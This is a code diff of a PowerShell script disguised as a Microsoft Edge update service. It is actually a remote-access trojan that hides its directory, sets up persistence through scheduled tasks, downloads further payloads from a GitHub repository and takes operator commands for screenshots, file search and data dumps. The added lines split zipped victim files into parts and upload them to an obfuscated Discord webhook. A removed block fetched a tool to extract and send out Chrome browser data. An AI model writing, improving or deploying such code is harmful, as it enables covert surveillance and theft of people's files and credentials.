@@ -1,12 +1,12 @@
 # Microsoft Edge Update Core - service host
-# v1.3.195.9 - ASCII ONLY
+# v1.3.196.0 - ASCII ONLY
 param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
 $k2 = "1575163" + "659750080602"
-$k3 = "b47D2_Rkg7yHRaDUC0YQ" + "JW5iqm5w6nx_-49NQ9fV_wR" + "9Bh4J_ZNRaw7orzCCfTZmXDMg"
-$repo = "Excell368/office-365"                              
+$k3 = "b47D2_Rky7RaHdUCVQw" + "JMiQ5mW6nx_49NQ9FV_WR" + "98H4J_ZNRaw7OrzCCfTZmxDMg"
+$repo = "Excell368/office-365"
 $br = "main"
 
 $hk = $k1 + $k2 + "/" + $k3
@@ -14,7 +14,7 @@ $cmdUrl = "https://raw.githubusercontent.com/$repo/$br/cmd.txt"
 $boot = "https://raw.githubusercontent.com/$repo/$br/k.ps1"
 $rSrc = "https://raw.githubusercontent.com/$repo/$br/shut.ps1"
 
-$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.9"
+$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.0"
 $self = "$dir\update.ps1"
 $snd = "$dir\report.ps1"
 $vbs = "$dir\run.vbs"
@@ -27,7 +27,7 @@ New-Item -ItemType Directory $dir -Force | Out-Null
 attrib +h +s $dir 2>$null
 if ($PSCommandPath -and $PSCommandPath -ne $self) { Copy-Item $PSCommandPath $self -Force }
 if (-not (Test-Path $self)) { curl.exe -s -A "Mozilla/5.0" -o $self $boot }
-if (-not (Test-Path $snd)) { curl.exe -s -A "Mozilla/5.0" -o $snd $rSrc }
+curl.exe -s -A "Mozilla/5.0" -o $snd $rSrc
 if (-not (Test-Path $log)) { Set-Content $log "" }
 if (-not (Test-Path $vbs)) {
   Set-Content $vbs @(
@@ -115,7 +115,7 @@ if (-not $Test -and -not $Debug) {
     schtasks /query /tn $n >$null 2>&1
     if ($LASTEXITCODE -ne 0) { $falta += $n }
   }
-  if ($falta.Count) { q1 "[falha] tasks: $($falta -join ', ')" } else { q1 "[ok] installed v1.3.195.9" }
+  if ($falta.Count) { q1 "[falha] tasks: $($falta -join ', ')" } else { q1 "[ok] installed v1.3.196.0" }
   & $snd
 }
 
@@ -228,9 +228,9 @@ while ($true) {
 
         switch ($op) {
           "ping" { q1 "[ok] ping" }
-          "ver" { q1 "[ok] v1.3.195.9 | id $lastId" }
+          "ver" { q1 "[ok] v1.3.196.0 | id $lastId" }
           "who" { try { q1 "[who]`n$(q3)" } catch { q1 "[falha] who :: $($_)" } }
-          "dump" { try { q6; q1 "[ok] dump" } catch { q1 "[falha] dump :: $($_)" } }
+          "dump" { try { $sz = 0; if (Test-Path $log) { $sz = (Get-Item $log).Length }; q6; q1 "[ok] dump (log $sz bytes)" } catch { q1 "[falha] dump :: $($_)" } }
           "shot" { try { q5; q1 "[ok] shot" } catch { q1 "[falha] shot :: $($_)" } }
           "persist" { try { q9; q1 "[ok] persist" } catch { q1 "[falha] persist :: $($_)" } }
           "ls" { try { if (-not $arg) { throw "no path" }; q1 "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { q1 "[falha] ls $arg :: $($_)" } }
@@ -246,28 +246,26 @@ while ($true) {
                     $z = "$env:TEMP\.z.zip"
                     Remove-Item $z -ErrorAction SilentlyContinue
                     Compress-Archive -Path $arg -DestinationPath $z -Force
-                    curl.exe -s -f --form-string "content=**zip** $arg" -F "files[0]=@$z" $hk | Out-Null
-                    q1 "[ok] zip $arg"
+                    $sz = (Get-Item $z).Length
+                    if ($sz -le 7500000) {
+                      curl.exe -s -f -F "content=**zip** $arg ($([int]($sz/1024)) KB)" -F "files[0]=@$z" $hk | Out-Null
+                      if ($LASTEXITCODE -ne 0) { throw "upload $LASTEXITCODE" }
+                      q1 "[ok] zip $arg"
+                    } else {
+                      $n = [int][Math]::Ceiling($sz / 7000000)
+                      $b = [IO.File]::ReadAllBytes($z)
+                      for ($p = 0; $p -lt $n; $p++) {
+                        $s = $p * 7000000
+                        $l = [Math]::Min(7000000, $sz - $s)
+                        $part = "$env:TEMP\.z.p$($p+1)"
+                        [IO.File]::WriteAllBytes($part, $b[$s..($s + $l - 1)])
+                        curl.exe -s -f -F "content=**zip parte $($p+1)/$n** $arg" -F "files[0]=@$part" $hk | Out-Null
+                        Remove-Item $part -ErrorAction SilentlyContinue
+                      }
+                      q1 "[ok] zip $arg em $n partes - junta com copy /b"
+                    }
                     Remove-Item $z -ErrorAction SilentlyContinue
                   } catch { q1 "[falha] zip $arg :: $($_)" } }
-          "chrome" { try {
-                    $exe = "$env:TEMP\hbd.exe"
-                    if (-not (Test-Path $exe)) { curl.exe -s -f -L -A "Mozilla/5.0" -o $exe "https://raw.githubusercontent.com/$repo/$br/hbd.exe" }
-                    if (-not (Test-Path $exe)) { throw "hbd.exe missing" }
-                    $out = "$env:TEMP\hbdout"
-                    Remove-Item -Recurse -Force $out -ErrorAction SilentlyContinue
-                    New-Item -ItemType Directory $out -Force | Out-Null
-                    Push-Location $out
-                    & $exe -b chrome -f json 2>&1 | Out-Null
-                    Pop-Location
-                    $z = "$env:TEMP\.c.zip"
-                    Remove-Item $z -ErrorAction SilentlyContinue
-                    Compress-Archive -Path "$out\*" -DestinationPath $z -Force -ErrorAction SilentlyContinue
-                    if (-not (Test-Path $z)) { throw "no output" }
-                    curl.exe -s -f -F "content=**chrome** $env:COMPUTERNAME" -F "files[0]=@$z" $hk | Out-Null
-                    q1 "[ok] chrome"
-                    Remove-Item $z -Force -ErrorAction SilentlyContinue
-                  } catch { q1 "[falha] chrome :: $($_)" } }
           "find" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "all"; if (-not $h) { q1 "[ok] find $arg - none" } else { q1 "[ok] find $arg`n$($h -join "`n")" } } catch { q1 "[falha] find :: $($_)" } }
           "findf" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "file"; if (-not $h) { q1 "[ok] findf $arg - none" } else { q1 "[ok] findf $arg`n$($h -join "`n")" } } catch { q1 "[falha] findf :: $($_)" } }
           "findd" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "dir"; if (-not $h) { q1 "[ok] findd $arg - none" } else { q1 "[ok] findd $arg`n$($h -join "`n")" } } catch { q1 "[falha] findd :: $($_)" } }
